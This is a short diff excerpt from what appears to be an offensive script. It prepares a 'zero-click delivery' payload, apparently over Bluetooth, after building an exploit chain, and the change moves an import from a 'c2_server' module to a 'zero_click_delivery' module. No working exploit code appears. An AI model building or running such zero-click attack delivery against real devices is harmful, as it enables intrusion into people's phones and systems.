@@ -51,7 +51,7 @@ print(f'[+] Chain payload: {len(chain)} bytes')
 echo "[*] Preparing zero-click delivery payloads..."
 mkdir -p delivery
 python3 -c "
-from c2_server import ZeroClickDelivery
+from zero_click_delivery import ZeroClickDelivery
 import os
 
 # Bluetooth payload
